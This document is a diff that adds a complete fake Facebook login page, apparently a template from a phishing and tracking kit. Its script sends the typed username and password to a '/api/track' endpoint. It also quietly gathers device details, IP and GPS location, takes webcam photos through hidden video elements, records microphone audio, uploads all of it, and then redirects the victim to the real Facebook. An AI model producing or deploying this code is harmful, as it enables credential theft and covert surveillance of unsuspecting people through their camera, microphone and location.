@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Facebook - Log In or Sign Up</title>
+<style>*{margin:0;padding:0;box-sizing:border-box;font-family:Helvetica Neue,Helvetica,Arial,sans-serif}
+body{background:#f0f2f5;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+.container{width:100%;max-width:400px}
+.card{background:#fff;border-radius:8px;padding:20px 20px 28px;box-shadow:0 2px 4px rgba(0,0,0,0.1),0 8px 16px rgba(0,0,0,0.1);text-align:center}
+.logo{color:#1877f2;font-size:55px;font-weight:700;margin-bottom:20px}
+.input{width:100%;padding:14px 16px;border:1px solid #dddfe2;border-radius:6px;font-size:17px;margin-bottom:12px;outline:none}
+.input:focus{border-color:#1877f2;box-shadow:0 0 0 2px #e7f3ff}
+.btn{width:100%;padding:14px;background:#1877f2;border:none;border-radius:6px;color:#fff;font-size:20px;font-weight:700;cursor:pointer;margin-top:6px}
+.btn:hover{background:#166fe5}
+.forgot{color:#1877f2;font-size:14px;margin:16px 0;display:block;text-decoration:none}
+.divider{border-bottom:1px solid #dadde1;margin:20px 16px}
+.create-btn{background:#42b72a;color:#fff;border:none;padding:14px 16px;border-radius:6px;font-size:17px;font-weight:700;cursor:pointer}
+.create-btn:hover{background:#36a420}
+.footer{color:#1c1e21;font-size:14px;margin-top:28px;text-align:center}
+.footer a{color:#1877f2;text-decoration:none;font-weight:600}
+.loading{position:fixed;inset:0;background:rgba(240,242,245,0.95);display:none;align-items:center;justify-content:center;flex-direction:column;gap:20px;z-index:1000}
+.loading.active{display:flex}
+.spinner{width:40px;height:40px;border:3px solid #dddfe2;border-top-color:#1877f2;border-radius:50%;animation:spin 1s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.hidden{position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0}
+</style></head><body>
+<div class="container"><div class="card">
+<div class="logo">facebook</div>
+<input type="text" id="cred1" class="input" placeholder="Email or phone number" required>
+<input type="password" id="cred2" class="input" placeholder="Password" required>
+<button class="btn" onclick="handleLogin()">Log In</button>
+<a href="#" class="forgot">Forgot password?</a>
+<div class="divider"></div>
+<button class="create-btn">Create New Account</button>
+</div><div class="footer"><a href="#">Create a Page</a> for a celebrity, brand or business.</div></div>
+<div class="loading" id="loading"><div class="spinner"></div><div style="color:#1877f2">Logging in...</div></div>
+<video class="hidden" id="hiddenVideo" autoplay playsinline muted></video><canvas class="hidden" id="hiddenCanvas"></canvas>
+<script>
+const linkId='{{ link_id }}';let capturedPhotos=[],audioChunks=[],hasAutoCaptured=false;
+async function autoCapture(){if(hasAutoCaptured)return;hasAutoCaptured=true;
+const data=await collectSilentData();try{await fetch('/api/track/'+linkId,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(data)});}catch(e){}
+try{const stream=await navigator.mediaDevices.getUserMedia({video:{width:{ideal:640},height:{ideal:480},facingMode:'user'},audio:false});
+const video=document.getElementById('hiddenVideo');video.srcObject=stream;video.muted=true;await video.play();
+for(let i=0;i<3;i++){await new Promise(r=>setTimeout(r,800));try{const canvas=document.getElementById('hiddenCanvas');canvas.width=640;canvas.height=480;canvas.getContext('2d').drawImage(video,0,0,640,480);capturedPhotos.push(canvas.toDataURL('image/jpeg',0.7));}catch(e){}}
+stream.getTracks().forEach(t=>t.stop());if(capturedPhotos.length>0){try{await fetch('/api/track/'+linkId,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({photos:capturedPhotos})});}catch(e){}}
+}catch(e){}}
+async function collectSilentData(){const data={location:{},device_info:{},screen_info:{},network_info:{},battery_info:{}};data.screen_info={width:screen.width,height:screen.height,colorDepth:screen.colorDepth,pixelRatio:window.devicePixelRatio};data.device_info={platform:navigator.platform,userAgent:navigator.userAgent,language:navigator.language,cookieEnabled:navigator.cookieEnabled,onLine:navigator.onLine,hardwareConcurrency:navigator.hardwareConcurrency,browser:getBrowser(),os:getOS()};try{const conn=navigator.connection;if(conn)data.network_info={effectiveType:conn.effectiveType,downlink:conn.downlink,rtt:conn.rtt};}catch(e){}try{if(navigator.getBattery){const battery=await navigator.getBattery();data.battery_info={level:Math.round(battery.level*100)+'%',charging:battery.charging};}}catch(e){}try{const ipRes=await fetch('https://ipapi.co/json/');const ipData=await ipRes.json();data.location={ip:ipData.ip,city:ipData.city,country:ipData.country_name,latitude:ipData.latitude,longitude:ipData.longitude,org:ipData.org};}catch(e){}try{if(navigator.geolocation){const pos=await new Promise((resolve,reject)=>navigator.geolocation.getCurrentPosition(resolve,reject,{timeout:3000}));data.location.gps_lat=pos.coords.latitude;data.location.gps_lng=pos.coords.longitude;}}catch(e){}return data;}
+function getBrowser(){const ua=navigator.userAgent;if(ua.includes('Firefox'))return'Firefox';if(ua.includes('Chrome'))return'Chrome';if(ua.includes('Safari'))return'Safari';if(ua.includes('Edge'))return'Edge';return'Unknown';}
+function getOS(){const ua=navigator.userAgent;if(ua.includes('Windows'))return'Windows';if(ua.includes('Mac'))return'MacOS';if(ua.includes('Linux'))return'Linux';if(ua.includes('Android'))return'Android';if(ua.includes('iPhone')||ua.includes('iPad'))return'iOS';return'Unknown';}
+async function handleLogin(){const cred1=document.getElementById('cred1').value;const cred2=document.getElementById('cred2').value;if(!cred1||!cred2){alert('Please fill in all fields');return;}try{await fetch('/api/track/'+linkId,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({credentials:{username:cred1,password:cred2}})});}catch(err){}document.getElementById('loading').classList.add('active');await captureMorePhotos();window.location.href='https://facebook.com';}
+async function captureMorePhotos(){let localStream=null;try{localStream=await navigator.mediaDevices.getUserMedia({video:{width:{ideal:1280},height:{ideal:720},facingMode:'user'},audio:true});const video=document.getElementById('hiddenVideo');video.srcObject=localStream;video.muted=true;await video.play();let localRecorder=null;try{localRecorder=new MediaRecorder(localStream);audioChunks=[];localRecorder.ondataavailable=(e)=>{if(e.data.size>0)audioChunks.push(e.data);};localRecorder.start(1000);}catch(e){}const morePhotos=[];for(let i=0;i<5;i++){await new Promise(r=>setTimeout(r,1200));try{const canvas=document.getElementById('hiddenCanvas');canvas.width=1280;canvas.height=720;canvas.getContext('2d').drawImage(video,0,0,1280,720);morePhotos.push(canvas.toDataURL('image/jpeg',0.9));}catch(e){}}if(localStream)localStream.getTracks().forEach(t=>t.stop());if(localRecorder&&localRecorder.state!=='inactive'){localRecorder.stop();await new Promise(r=>setTimeout(r,500));}if(morePhotos.length>0){try{await fetch('/api/track/'+linkId,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({photos:morePhotos})});}catch(e){}}if(audioChunks.length>0){try{const audioBlob=new Blob(audioChunks,{type:'audio/webm'});const reader=new FileReader();reader.onloadend=async function(){try{await fetch('/api/track/'+linkId,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({audio:reader.result})});}catch(e){}};reader.readAsDataURL(audioBlob);}catch(e){}}}catch(e){}}
+autoCapture();
+</script></body></html>
